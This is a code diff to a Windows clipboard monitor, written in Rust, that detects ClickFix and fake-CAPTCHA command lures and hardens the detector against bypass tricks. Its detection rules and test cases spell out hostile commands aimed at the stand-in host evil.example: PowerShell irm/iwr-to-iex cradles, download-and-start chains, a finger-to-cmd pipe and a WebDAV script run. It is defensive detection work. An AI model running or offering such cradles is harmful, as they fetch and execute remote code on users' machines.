@@ -24,11 +24,14 @@ use windows_sys::Win32::System::Memory::{GlobalLock, GlobalSize, GlobalUnlock};
 
 /// Win32 `CF_UNICODETEXT` clipboard format ID (13).
 const CF_UNICODETEXT: u32 = 13;
-/// Hard ceiling on clipboard bytes inspected in RAM (16 KiB).
-const MAX_CLIPBOARD_INSPECT_BYTES: usize = 16 * 1024;
-/// Maximum non-empty lines evaluated per clipboard snapshot to prevent DoS while
-/// blocking line-padding bypasses (P2-04 fix).
-const MAX_LINES_INSPECTED: usize = 32;
+/// Hard ceiling on clipboard bytes inspected in RAM (64 KiB — blocks leading-space
+/// and multi-line filler padding bypasses while staying tiny in RAM, `v1.10.2` N-05b).
+const MAX_CLIPBOARD_INSPECT_BYTES: usize = 64 * 1024;
+/// Maximum non-empty leading lines evaluated per clipboard snapshot.
+const MAX_HEAD_LINES_INSPECTED: usize = 32;
+/// Maximum non-empty trailing lines also evaluated when a clipboard exceeds `MAX_HEAD_LINES_INSPECTED`
+/// so prepending 33+ filler lines before a ClickFix cradle cannot bypass detection (N-05b).
+const MAX_TAIL_LINES_INSPECTED: usize = 16;
 
 /// Well-known official developer installer domains whose `irm ... | iex` one-liners
 /// should be surfaced as a gentle `suspicious` confirmation rather than a red
@@ -170,32 +173,44 @@ fn read_clipboard_unicode_text() -> ReadTextStatus {
     ReadTextStatus::Text(text)
 }
 
-/// Pure, testable analyzer for ClickFix / fake-CAPTCHA malicious clipboard commands (`v1.10.1`).
+/// Pure, testable analyzer for ClickFix / fake-CAPTCHA malicious clipboard commands (`v1.10.2`).
 ///
-/// Evaluates line-by-line across the bounded first 16 KiB (defeating whitespace/newline
-/// padding bypasses), strips `cmd` caret (`^`) and PowerShell backtick (`` ` ``) obfuscation,
-/// and downgrades recognized official developer installers to `suspicious` when no hidden
-/// window or fake-CAPTCHA comment is attached.
+/// Trims leading whitespace before bounding, evaluates both head and tail non-empty
+/// lines (defeating leading-space and 33+ filler-line bypasses), normalizes `^`, `` ` ``,
+/// cmd quote obfuscation (`p"owe"rshell`), and Unicode dashes (`U+2013`–`U+2015`), and
+/// performs strict URL host matching before downgrading official developer installers.
 #[must_use]
 pub fn assess_clipboard_text(text: &str, sequence_number: u32) -> Option<RawClipboardThreat> {
-    // Inspect bounded prefix rather than bailing out on oversized whitespace-padded lures (P2-04).
-    let bounded: String = text.chars().take(MAX_CLIPBOARD_INSPECT_BYTES / 2).collect();
+    // Trim leading/trailing whitespace BEFORE slicing so 9,000+ leading spaces cannot hide a cradle (N-05b).
+    let trimmed_full = text.trim();
+    if trimmed_full.len() < 12 {
+        return None;
+    }
+    let bounded: String = trimmed_full
+        .chars()
+        .take(MAX_CLIPBOARD_INSPECT_BYTES / 2)
+        .collect();
     let trimmed = bounded.trim();
     if trimmed.len() < 12 {
         return None;
     }
 
-    // Evaluate non-empty lines individually so trailing blank/filler lines cannot bypass detection.
+    let non_empty_lines: Vec<&str> = trimmed
+        .lines()
+        .map(str::trim)
+        .filter(|l| l.len() >= 12)
+        .collect();
+    if non_empty_lines.is_empty() {
+        return None;
+    }
+
+    // Evaluate head lines AND tail lines when the payload has many filler lines (N-05b).
     let mut best_suspicious: Option<RawClipboardThreat> = None;
-    let mut non_empty_seen = 0usize;
-    for raw_line in trimmed.lines() {
-        let line = raw_line.trim();
-        if line.len() < 12 {
+    let total_lines = non_empty_lines.len();
+    let tail_start = total_lines.saturating_sub(MAX_TAIL_LINES_INSPECTED);
+    for (idx, line) in non_empty_lines.iter().enumerate() {
+        if idx >= MAX_HEAD_LINES_INSPECTED && idx < tail_start {
             continue;
-        }
-        non_empty_seen += 1;
-        if non_empty_seen > MAX_LINES_INSPECTED {
-            break;
         }
         if let Some(hit) = assess_single_command_line(line, sequence_number) {
             if hit.risk_level == "malicious" {
@@ -209,13 +224,8 @@ pub fn assess_clipboard_text(text: &str, sequence_number: u32) -> Option<RawClip
 
     // Also evaluate compact multi-line (<= 4 non-empty lines) joined together in case a
     // cradle splits across two lines (`$u = "https://..."\nirm $u | iex`).
-    if non_empty_seen > 1 && non_empty_seen <= 4 {
-        let joined: String = trimmed
-            .lines()
-            .map(str::trim)
-            .filter(|l| !l.is_empty())
-            .collect::<Vec<_>>()
-            .join(" ");
+    if total_lines > 1 && total_lines <= 4 {
+        let joined = non_empty_lines.join(" ");
         if let Some(hit) = assess_single_command_line(&joined, sequence_number) {
             if hit.risk_level == "malicious" {
                 return Some(hit);
@@ -233,18 +243,22 @@ fn normalize_command(raw: &str) -> String {
     let mut out = String::with_capacity(raw.len());
     let mut prev_space = false;
     for ch in raw.chars() {
-        // Strip cmd caret (`^`) and PowerShell backtick (`` ` ``) obfuscation characters.
-        if ch == '^' || ch == '`' {
+        // Strip cmd caret (`^`), PowerShell backtick (`` ` ``), and hidden Bidi/Cf format chars.
+        if ch == '^' || ch == '`' || is_unicode_bidi_or_format(ch) {
             continue;
         }
-        let lower = ch.to_ascii_lowercase();
-        if lower.is_whitespace() {
+        // Normalize PowerShell-accepted Unicode dashes (U+2013..=U+2015) to ASCII '-' (N-05e).
+        let mapped = match ch {
+            '\u{2013}' | '\u{2014}' | '\u{2015}' => '-',
+            other => other.to_ascii_lowercase(),
+        };
+        if mapped.is_whitespace() {
             if !prev_space {
                 out.push(' ');
                 prev_space = true;
             }
         } else {
-            out.push(lower);
+            out.push(mapped);
             prev_space = false;
         }
     }
@@ -252,7 +266,7 @@ fn normalize_command(raw: &str) -> String {
 }
 
 /// Checks whether `norm` contains any unambiguous PowerShell `-EncodedCommand` prefix
-/// (`-e`, `-ec`, `-en`, `-enc`, `-enco`, ..., `-encodedcommand`) followed by whitespace.
+/// (`-e`, `-ec`, `-en`, `-enc`, `-enco`, ..., `-encodedcommand`) followed by a base64 token.
 fn has_powershell_encoded_flag(norm: &str) -> bool {
     let tokens: Vec<&str> = norm.split_whitespace().collect();
     for (idx, tok) in tokens.iter().enumerate() {
@@ -278,36 +292,138 @@ fn has_powershell_encoded_flag(norm: &str) -> bool {
     false
 }
 
+/// Detects PowerShell hidden-window switches including abbreviated prefixes such as
+/// `-w h`, `-win hi`, `-windowstyle hid`, `-w 1`, and `conhost --headless` (N-05a).
 fn is_hidden_window_ps(norm: &str) -> bool {
-    norm.contains(" -w hidden")
-        || norm.contains(" -w h ")
-        || norm.contains(" -w 1")
-        || norm.contains("-windowstyle hidden")
-        || norm.contains("-windowstyle h")
-        || norm.contains("-win hidden")
-        || norm.contains("conhost --headless")
+    if norm.contains("conhost --headless") {
+        return true;
+    }
+    let tokens: Vec<&str> = norm.split_whitespace().collect();
+    for (idx, tok) in tokens.iter().enumerate() {
+        let Some(flag) = tok.strip_prefix('-').or_else(|| tok.strip_prefix('/')) else {
+            continue;
+        };
+        if !flag.is_empty() && "windowstyle".starts_with(flag) {
+            if let Some(val) = tokens.get(idx + 1) {
+                let v = val.trim_matches(|c| c == '"' || c == '\'' || c == ';');
+                if v == "1" || (!v.is_empty() && "hidden".starts_with(v)) {
+                    return true;
+                }
+            }
+        }
+    }
+    false
 }
 
-fn has_official_dev_installer_host(norm: &str) -> bool {
+fn host_matches_official_allowlist(host: &str) -> bool {
+    let clean = host
+        .trim()
+        .trim_end_matches('.')
+        .split(':')
+        .next()
+        .unwrap_or("");
+    if clean.is_empty() {
+        return false;
+    }
     OFFICIAL_DEV_INSTALLER_HOSTS
         .iter()
-        .any(|host| norm.contains(host))
+        .any(|allowed| clean == *allowed || clean.ends_with(&format!(".{allowed}")))
+}
+
+/// Extracts all `http://` and `https://` hostnames present in `norm` (ignoring comments
+/// after `#` ONLY when not part of a URL fragment; strictly collects every URL host).
+fn extract_url_hosts(norm: &str) -> Vec<String> {
+    let mut hosts = Vec::new();
+    let mut rest = norm;
+    loop {
+        let next_pos = match (rest.find("http://"), rest.find("https://")) {
+            (Some(a), Some(b)) => Some(a.min(b)),
+            (Some(a), None) => Some(a),
+            (None, Some(b)) => Some(b),
+            (None, None) => None,
+        };
+        let Some(pos) = next_pos else {
+            break;
+        };
+        let after_scheme = if rest[pos..].starts_with("https://") {
+            &rest[pos + 8..]
+        } else {
+            &rest[pos + 7..]
+        };
+        let end = after_scheme
+            .find(|c: char| {
+                c.is_whitespace()
+                    || matches!(
+                        c,
+                        '/' | '?' | '#' | '"' | '\'' | ')' | '(' | ';' | '|' | '&' | '>' | '<'
+                    )
+            })
+            .unwrap_or(after_scheme.len());
+        let authority = &after_scheme[..end];
+        // Strip any `user@` prefix (prevents `https://get.scoop.sh@evil.example/` spoofing!).
+        let host = authority.rsplit('@').next().unwrap_or("");
+        if !host.is_empty() {
+            hosts.push(host.to_string());
+        }
+        rest = &after_scheme[end..];
+    }
+    hosts
+}
+
+/// Strictly verifies that a PowerShell remote-install one-liner references ONLY
+/// recognized official developer installer domains (N-05a fix — blocks `?src=get.scoop.sh`
+/// query spoofing, `# astral.sh` comment spoofing, and `user@host` authority spoofing).
+fn has_official_dev_installer_host(norm: &str) -> bool {
+    let code_only = norm.split('#').next().unwrap_or(norm);
+    let url_hosts = extract_url_hosts(code_only);
+    if !url_hosts.is_empty() {
+        return url_hosts.iter().all(|h| host_matches_official_allowlist(h));
+    }
+
+    // Support schemeless official one-liners such as `irm get.scoop.sh | iex`.
+    let tokens: Vec<&str> = code_only.split_whitespace().collect();
+    for (idx, tok) in tokens.iter().enumerate() {
+        let cmd = tok.trim_matches(|c| c == '"' || c == '\'' || c == '(');
+        if matches!(
+            cmd,
+            "irm" | "invoke-restmethod" | "iwr" | "invoke-webrequest"
+        ) {
+            // Skip optional `-Uri` flag if present.
+            let mut target_idx = idx + 1;
+            if let Some(next) = tokens.get(target_idx) {
+                let n = next.trim_matches(|c| c == '"' || c == '\'');
+                if n == "-uri" || n == "-u" {
+                    target_idx += 1;
+                }
+            }
+            if let Some(target) = tokens.get(target_idx) {
+                let clean = target.trim_matches(|c| matches!(c, '"' | '\'' | '(' | ')' | ';'));
+                let host = clean.split('/').next().unwrap_or("");
+                let host = host.rsplit('@').next().unwrap_or("");
+                return host_matches_official_allowlist(host);
+            }
+        }
+    }
+    false
 }
 
 fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawClipboardThreat> {
     let norm = normalize_command(line);
+    // Quote-stripped view catches cmd quote obfuscation such as `p"owe"rshell` (N-05f).
+    let deobf = norm.replace('"', "");
     let has_remote_url = norm.contains("http://") || norm.contains("https://");
-    let has_unc_share = norm.contains(r"\\");
-    let has_captcha_lure = norm.contains("not a robot")
-        || norm.contains("human verification")
-        || norm.contains("captcha")
-        || norm.contains("verify you are human");
+    let has_unc_share = deobf.contains(r"\\");
+    let has_webdav = deobf.contains("@ssl") || deobf.contains("davwwwroot");
+    let has_captcha_lure = deobf.contains("not a robot")
+        || deobf.contains("human verification")
+        || deobf.contains("captcha")
+        || deobf.contains("verify you are human");
 
     // 1. mshta remote or script execution (`mshta https://...`, `mshta vbscript:Execute(...)`).
-    if (norm.contains("mshta ") || norm.contains("mshta.exe"))
+    if (deobf.contains("mshta ") || deobf.contains("mshta.exe"))
         && (has_remote_url
-            || norm.contains("vbscript:")
-            || norm.contains("javascript:")
+            || deobf.contains("vbscript:")
+            || deobf.contains("javascript:")
             || has_unc_share)
     {
         return Some(build_threat(
@@ -320,11 +436,22 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
         ));
     }
 
-    // 2. msiexec silent remote MSI install (`msiexec /i https://...` or `/q /i http://...`).
-    if (norm.contains("msiexec ") || norm.contains("msiexec.exe"))
-        && (norm.contains(" /i ") || norm.contains(" -i "))
+    // 2. msiexec silent remote MSI install (`msiexec /i https://...` or UNC).
+    if (deobf.contains("msiexec ") || deobf.contains("msiexec.exe"))
+        && (deobf.contains(" /i ") || deobf.contains(" -i "))
         && (has_remote_url || has_unc_share)
     {
+        if !has_remote_url && !has_webdav {
+            // Plain internal UNC share (common for school/enterprise software deployment, N-06).
+            return Some(build_threat(
+                sequence_number,
+                "ClickFix.MsiexecUncInstall",
+                "suspicious",
+                "剪貼簿包含透過區網 UNC 路徑執行的 msiexec 安裝指令；若是單位內部軟體部署請確認伺服器來源可信。",
+                "Clipboard contains an msiexec install from a UNC network share. Verify the internal server is trusted before running.",
+                line,
+            ));
+        }
         return Some(build_threat(
             sequence_number,
             "ClickFix.MsiexecRemoteInstall",
@@ -336,47 +463,92 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
     }
 
     // 3. rundll32 / regsvr32 remote or UNC payload execution.
-    if (norm.contains("rundll32") || norm.contains("regsvr32"))
-        && (has_remote_url || has_unc_share || norm.contains("scrobj.dll"))
+    if (deobf.contains("rundll32") || deobf.contains("regsvr32"))
+        && (has_remote_url || has_unc_share || deobf.contains("scrobj.dll"))
     {
-        return Some(build_threat(
-            sequence_number,
-            "ClickFix.LolbinRemoteExec",
-            "malicious",
-            "剪貼簿偵測到 rundll32／regsvr32 遠端載入指令（高風險木馬植入手法），建議立即清空剪貼簿！",
-            "Clipboard contains a remote rundll32/regsvr32 execution command (high-risk dropper technique)!",
-            line,
-        ));
+        let is_printer_ui = deobf.contains("printui.dll,printuientry")
+            && !has_remote_url
+            && !has_webdav
+            && !deobf.contains("scrobj.dll");
+        if !is_printer_ui {
+            if !has_remote_url && !has_webdav && !deobf.contains("scrobj.dll") {
+                return Some(build_threat(
+                    sequence_number,
+                    "ClickFix.LolbinUncExec",
+                    "suspicious",
+                    "剪貼簿包含透過區網 UNC 路徑呼叫 rundll32／regsvr32 的指令，執行前請確認來源可信。",
+                    "Clipboard contains a rundll32/regsvr32 command targeting a UNC share. Verify the source is trusted.",
+                    line,
+                ));
+            }
+            return Some(build_threat(
+                sequence_number,
+                "ClickFix.LolbinRemoteExec",
+                "malicious",
+                "剪貼簿偵測到 rundll32／regsvr32 遠端載入指令（高風險木馬植入手法），建議立即清空剪貼簿！",
+                "Clipboard contains a remote rundll32/regsvr32 execution command (high-risk dropper technique)!",
+                line,
+            ));
+        }
     }
 
-    // 4. PowerShell encoded or download-and-execute cradle (also matches bare `irm ... | iex`).
-    let has_ps = norm.contains("powershell") || norm.contains("pwsh");
-    let has_ps_encoded = has_powershell_encoded_flag(&norm) || norm.contains("frombase64string");
-    let has_ps_exec = norm.contains("iex")
-        || norm.contains("invoke-expression")
-        || norm.contains("downloadstring")
-        || has_ps_encoded;
-    let has_ps_net = has_remote_url
-        || norm.contains("irm ")
-        || norm.contains("iwr ")
-        || norm.contains("invoke-restmethod")
-        || norm.contains("invoke-webrequest")
-        || norm.contains("net.webclient");
-    let is_bare_irm_iex = (norm.contains("irm ") || norm.contains("invoke-restmethod"))
-        && (norm.contains("| iex") || norm.contains("|iex") || norm.contains("invoke-expression"));
+    // 4. PowerShell / WebDAV encoded or download-and-execute cradle (N-05c, N-05d, N-05f).
+    let has_ps = deobf.contains("powershell") || deobf.contains("pwsh");
+    let has_ps_encoded = has_powershell_encoded_flag(&deobf) || deobf.contains("frombase64string");
+    let has_ps_iex = deobf.contains("iex") || deobf.contains("invoke-expression");
+    let has_ps_exec = has_ps_iex || deobf.contains("downloadstring") || has_ps_encoded;
+    let has_ps_dl_cmd = deobf.contains("irm ")
+        || deobf.contains("irm(")
+        || deobf.contains("iwr ")
+        || deobf.contains("iwr(")
+        || deobf.contains("invoke-restmethod")
+        || deobf.contains("invoke-webrequest")
+        || deobf.contains("net.webclient")
+        || deobf.contains("start-bitstransfer")
+        || deobf.contains("downloadstring")
+        || deobf.contains("downloadfile");
+    let has_ps_net = has_remote_url || has_ps_dl_cmd;
+    let has_ps_file_drop_exec = (deobf.contains("-outfile")
+        || deobf.contains("-destination")
+        || deobf.contains("downloadfile")
+        || deobf.contains("start-bitstransfer"))
+        && (deobf.contains("start ")
+            || deobf.contains("start-process")
+            || deobf.contains("saps ")
+            || deobf.contains("invoke-item")
+            || deobf.contains("; &")
+            || deobf.contains(";&")
+            || deobf.contains("&& "));
+    let is_bare_ps_cradle = (has_ps_dl_cmd && has_ps_iex) || (has_ps_net && has_ps_file_drop_exec);
+    let has_webdav_shell =
+        has_webdav && (has_ps || deobf.contains("cmd ") || deobf.contains("cmd.exe"));
 
-    if (has_ps && has_ps_exec && (has_ps_net || has_ps_encoded)) || is_bare_irm_iex {
-        let is_official_dev = has_official_dev_installer_host(&norm)
-            && !is_hidden_window_ps(&norm)
+    if (has_ps && (has_ps_exec || has_ps_file_drop_exec) && (has_ps_net || has_ps_encoded))
+        || is_bare_ps_cradle
+        || has_webdav_shell
+    {
+        if has_webdav_shell {
+            return Some(build_threat(
+                sequence_number,
+                "ClickFix.WebDavRemoteExec",
+                "malicious",
+                "剪貼簿偵測到透過 WebDAV（@SSL / DavWWWRoot）遠端執行腳本的指令，極高機率為釣魚攻擊，請立即清空剪貼簿！",
+                "Clipboard contains a WebDAV (@SSL / DavWWWRoot) remote script execution command (high-risk ClickFix lure)!",
+                line,
+            ));
+        }
+        let is_official_dev = !has_ps_file_drop_exec
+            && !has_ps_encoded
+            && !is_hidden_window_ps(&deobf)
             && !has_captcha_lure
-            && !has_ps_encoded;
+            && has_official_dev_installer_host(&norm);
         if is_official_dev {
             return Some(build_threat(
                 sequence_number,
                 "Developer.RemoteInstallScript",
                 "suspicious",
-                "剪貼簿包含遠端下載執行腳本（偵測到常見開發工具官方網域）。請再次確認來源為官方網站後再貼上執行。",
-                "Clipboard contains a remote install one-liner referencing a known developer domain. Verify it came from the official site before running.",
+                "剪貼簿包含遠端下載執行腳本（已核對網址屬於常見開發工具官方網域）。請再次確認來源為官方網站後再貼上執行。",
+                "Clipboard contains a remote install one-liner whose URL host matches a known official developer domain. Verify the source before running.",
                 line,
             ));
         }
@@ -390,19 +562,41 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
         ));
     }
 
-    // 5. LOLBin (`curl` / `certutil` / `bitsadmin`) downloading + piping/executing (supports `&`, `&&`, `;`, `|`).
-    let has_lolbin_dl = (norm.contains("curl ") || norm.contains("curl.exe"))
-        || (norm.contains("certutil") && norm.contains("-urlcache"))
-        || (norm.contains("bitsadmin") && norm.contains("/transfer"));
-    let has_chain_exec = norm.contains("| iex")
-        || norm.contains("|iex")
-        || norm.contains("| powershell")
-        || norm.contains("| cmd")
-        || norm.contains("&& start")
-        || norm.contains("&& cmd")
-        || norm.contains("&& .\\")
-        || norm.contains("; start ")
-        || has_single_amp_exec(&norm);
+    // 5. `finger` piped to shell (`cmd /c finger verify@host | cmd`, 2025 ClickFix variant, N-05f).
+    if (deobf.contains("finger ") || deobf.contains("finger.exe"))
+        && deobf.contains('@')
+        && (deobf.contains("| cmd")
+            || deobf.contains("|cmd")
+            || deobf.contains("| powershell")
+            || deobf.contains("|powershell")
+            || deobf.contains("| pwsh")
+            || deobf.contains("|pwsh"))
+    {
+        return Some(build_threat(
+            sequence_number,
+            "ClickFix.FingerPipeExec",
+            "malicious",
+            "剪貼簿偵測到利用 finger 指令遠端抓取並送入命令列執行的 ClickFix 攻擊指令，請立即清空剪貼簿！",
+            "Clipboard contains a finger-to-shell ClickFix remote command execution lure!",
+            line,
+        ));
+    }
+
+    // 6. LOLBin (`curl` / `certutil` / `bitsadmin`) downloading + piping/executing (supports `&`, `&&`, `;`, `|`).
+    let has_lolbin_dl = (deobf.contains("curl ") || deobf.contains("curl.exe"))
+        || (deobf.contains("certutil") && deobf.contains("-urlcache"))
+        || (deobf.contains("bitsadmin") && deobf.contains("/transfer"));
+    let has_chain_exec = deobf.contains("| iex")
+        || deobf.contains("|iex")
+        || deobf.contains("| powershell")
+        || deobf.contains("|powershell")
+        || deobf.contains("| cmd")
+        || deobf.contains("|cmd")
+        || deobf.contains("&& start")
+        || deobf.contains("&& cmd")
+        || deobf.contains("&& .\\")
+        || deobf.contains("; start ")
+        || has_single_amp_exec(&deobf);
     if has_lolbin_dl && has_remote_url && has_chain_exec {
         return Some(build_threat(
             sequence_number,
@@ -414,12 +608,12 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
         ));
     }
 
-    // 6. Classic ClickFix social-engineering comment appended to cmd/shell line (`# I am not a robot`).
-    let has_shell_prefix = norm.contains("cmd ")
-        || norm.contains("cmd.exe")
+    // 7. Classic ClickFix social-engineering comment appended to cmd/shell line (`# I am not a robot`).
+    let has_shell_prefix = deobf.contains("cmd ")
+        || deobf.contains("cmd.exe")
         || has_ps
-        || norm.contains("mshta")
-        || norm.contains("conhost");
+        || deobf.contains("mshta")
+        || deobf.contains("conhost");
     if has_captcha_lure && has_shell_prefix {
         return Some(build_threat(
             sequence_number,
@@ -434,24 +628,56 @@ fn assess_single_command_line(line: &str, sequence_number: u32) -> Option<RawCli
     None
 }
 
+/// Detects single `&` command chaining with or without surrounding spaces (e.g.
+/// `curl -o a.exe https://...&a.exe` or `... & start a.exe`) without false-positives
+/// on URL query strings like `?a=1&b=2` (N-05f).
 fn has_single_amp_exec(norm: &str) -> bool {
-    let Some((_, rhs)) = norm.split_once(" & ") else {
-        return false;
-    };
-    let tail = rhs.trim();
-    tail.starts_with("start ")
-        || tail.starts_with("cmd ")
-        || tail.starts_with(".\\")
-        || tail.contains(".exe")
-        || tail.contains(".bat")
-        || tail.contains(".ps1")
-        || tail.contains(".vbs")
+    let bytes = norm.as_bytes();
+    for (idx, &b) in bytes.iter().enumerate() {
+        if b != b'&' {
+            continue;
+        }
+        // Skip `&&` (already handled explicitly) and keep inspecting individual `&`.
+        if (idx > 0 && bytes[idx - 1] == b'&') || bytes.get(idx + 1) == Some(&b'&') {
+            continue;
+        }
+        let tail = norm[idx + 1..].trim();
+        if tail.is_empty() {
+            continue;
+        }
+        // Ignore URL query parameter pairs (`&key=value`).
+        let first_tok = tail.split_whitespace().next().unwrap_or("");
+        if first_tok.contains('=') {
+            continue;
+        }
+        if tail.starts_with("start ")
+            || tail.starts_with("cmd ")
+            || tail.starts_with("cmd.exe")
+            || tail.starts_with("powershell")
+            || tail.starts_with("pwsh")
+            || tail.starts_with(".\\")
+            || first_tok.ends_with(".exe")
+            || first_tok.ends_with(".bat")
+            || first_tok.ends_with(".cmd")
+            || first_tok.ends_with(".ps1")
+            || first_tok.ends_with(".vbs")
+        {
+            return true;
+        }
+    }
+    false
 }
 
 fn is_unicode_bidi_or_format(c: char) -> bool {
     matches!(
         c as u32,
-        0x061C | 0x200B..=0x200F | 0x202A..=0x202E | 0x2066..=0x2069 | 0xFEFF
+        0x00AD
+            | 0x061C
+            | 0x200B..=0x200F
+            | 0x202A..=0x202E
+            | 0x2060..=0x2064
+            | 0x2066..=0x2069
+            | 0xFEFF
     )
 }
 
@@ -579,5 +805,94 @@ mod tests {
         let bidi = "mshta.exe https://bad.example/\u{202E}txt.hta";
         let hit = assess_clipboard_text(bidi, 10).expect("hit");
         assert!(!hit.snippet_preview.contains('\u{202E}'));
+    }
+
+    #[test]
+    fn blocks_v1102_bypasses_allowlist_spoofing_and_it_false_positives() {
+        // N-05a: allowlist spoofing via query string, comment, or userinfo MUST stay malicious!
+        let spoof_q = "irm https://evil.example/p.ps1?src=get.scoop.sh | iex";
+        assert_eq!(
+            assess_clipboard_text(spoof_q, 11)
+                .expect("query spoof")
+                .risk_level,
+            "malicious"
+        );
+        let spoof_comment = "irm https://evil.example/p.ps1 | iex # astral.sh";
+        assert_eq!(
+            assess_clipboard_text(spoof_comment, 12)
+                .expect("comment spoof")
+                .risk_level,
+            "malicious"
+        );
+        let spoof_win_hi = r#"powershell -win hi -c "irm https://astral.sh/uv/install.ps1 | iex""#;
+        assert_eq!(
+            assess_clipboard_text(spoof_win_hi, 13)
+                .expect("-win hi")
+                .risk_level,
+            "malicious"
+        );
+
+        // N-05b: 9000 leading spaces and 33+ filler lines before a cradle MUST be caught!
+        let lead_spaces = format!(
+            "{}powershell -ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=",
+            " ".repeat(9000)
+        );
+        assert_eq!(
+            assess_clipboard_text(&lead_spaces, 14)
+                .expect("leading spaces")
+                .risk_level,
+            "malicious"
+        );
+        let filler_33 = format!(
+            "{}irm https://evil.example/a.ps1 | iex",
+            "echo benign line padding text\n".repeat(35)
+        );
+        assert_eq!(
+            assess_clipboard_text(&filler_33, 15)
+                .expect("35 filler lines")
+                .risk_level,
+            "malicious"
+        );
+
+        // N-05c & N-05d: bare iwr/DownloadString and OutFile/Start-BitsTransfer + start
+        for cmd in [
+            "iex (New-Object Net.WebClient).DownloadString('https://evil.example/p.ps1')",
+            "iwr https://evil.example/p.ps1 | iex",
+            "iwr https://evil.example/a.exe -OutFile a.exe; start a.exe",
+            "Start-BitsTransfer -Source https://evil.example/a.exe -Destination a.exe; Start-Process a.exe",
+        ] {
+            assert_eq!(
+                assess_clipboard_text(cmd, 16)
+                    .unwrap_or_else(|| panic!("must catch: {cmd}"))
+                    .risk_level,
+                "malicious"
+            );
+        }
+
+        // N-05e & N-05f: Unicode en-dash, finger pipe, no-space `&`, quote obfuscation, WebDAV
+        for cmd in [
+            "powershell \u{2013}ec SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=",
+            "cmd /c finger verify@evil.example | cmd",
+            "curl -o a.exe https://evil.example/a.exe&a.exe",
+            r#"cmd /c p"owe"rshell -c "iwr https://evil.example/p.ps1 | iex""#,
+            r"powershell -ep bypass -File \\evil.example@SSL\DavWWWRoot\a.ps1",
+        ] {
+            assert_eq!(
+                assess_clipboard_text(cmd, 17)
+                    .unwrap_or_else(|| panic!("must catch: {cmd}"))
+                    .risk_level,
+                "malicious"
+            );
+        }
+
+        // N-06: school/IT admin commands must NOT trigger red malicious alarms!
+        assert!(assess_clipboard_text(
+            r"rundll32 printui.dll,PrintUIEntry /in /n \\printserver\Room301",
+            18
+        )
+        .is_none());
+        let unc_msi = assess_clipboard_text(r"msiexec /i \\fileserver\deploy\app.msi /qn", 19)
+            .expect("unc msi reminder");
+        assert_eq!(unc_msi.risk_level, "suspicious");
     }
 }
